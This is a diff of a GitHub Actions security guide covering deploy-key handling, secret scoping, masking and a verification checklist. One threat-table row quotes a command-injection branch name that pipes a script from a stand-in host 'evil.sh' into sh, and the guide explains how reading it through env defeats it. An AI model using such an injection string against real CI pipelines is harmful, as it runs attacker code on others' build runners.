@@ -48,7 +48,7 @@
 | Attacker names a branch `a";curl${IFS}evil.sh\|sh;"` | Branch name is read through `env:` as `"$Ref"`; it is data, never shell code |
 | Workflow uploads `${{ github.workspace }}` as an artifact after checkout | With `persist-credentials: false` no token is in `.git/config`; without it, anyone who can download the artifact gets a live token |
 | Base64 of the key appears in an error message | Not masked (only exact values are); the step registered the derived value with `::add-mask::` first, so it shows `***` |
-| `if: secrets.DEPLOY_KEY != ''` written in a job condition | Not allowed in `if:`; map the secret to a step `env:` value and test `env.HasKey` inside the step |
+| `if: secrets.DEPLOY_KEY != ''` written in a condition | The `secrets` context is not allowed in `if:` and the workflow is rejected; set job `env: HasKey: ${{ secrets.DEPLOY_KEY != '' }}` (a boolean, never the value) and use `if: env.HasKey == 'true'` on the step |
 | Same name defined as repo secret and `production` environment secret | The environment value wins for jobs in that environment; delete the repo-level copy so no other branch can read it |
 | Data at 100×: 30 client repos, 3 environments each | One deploy key per repo and server, never shared; rotation is a script looping `gh secret set --env` per repo, recorded with date and owner |
 | Twice / parallel: key rotated while a deploy is running | Old and new keys are both in `authorized_keys` until one deploy with the new key passes; the running deploy finishes on the old one |
@@ -76,6 +76,7 @@ jobs:
           DeployKey: ${{ secrets.DEPLOY_KEY }}
           KnownHosts: ${{ secrets.KNOWN_HOSTS }}
         run: |
+          umask 077
           install -m 700 -d ~/.ssh
           printf '%s\n' "$DeployKey" > ~/.ssh/id_ed25519
           chmod 600 ~/.ssh/id_ed25519
@@ -98,9 +99,9 @@ The commit message is passed through `env:` and built into JSON by `jq`, never s
 ## Verify
 
 - [ ] `[M]` `grep -rn "pull_request_target\|workflow_run" .github/workflows` finds none, or none that checks out PR code.
-- [ ] `[M]` `grep -rnE 'run:.*\$\{\{ *github\.(event|head_ref)' .github/workflows` finds nothing.
+- [ ] `[M]` `grep -rnE '\$\{\{ *github\.(event\.|head_ref)' .github/workflows` shows each hit under an `env:` key, none inside a `run:` script (multi-line scripts included).
 - [ ] `[M]` Repository secrets list (`gh secret list`) holds no production value; `gh secret list --env production` holds them.
-- [ ] `[S]` Pushing a test branch that targets `environment: production` fails with a branch-protection message.
+- [ ] `[S]` A job on a test branch that targets `environment: production` fails with "not allowed to deploy to production due to environment protection rules".
 - [ ] `[S]` Every `actions/checkout` in a job that uploads an artifact has `persist-credentials: false`.
 - [ ] `[A]` The cloud role's trust policy subject is the `production` environment, not `repo:*`.
 
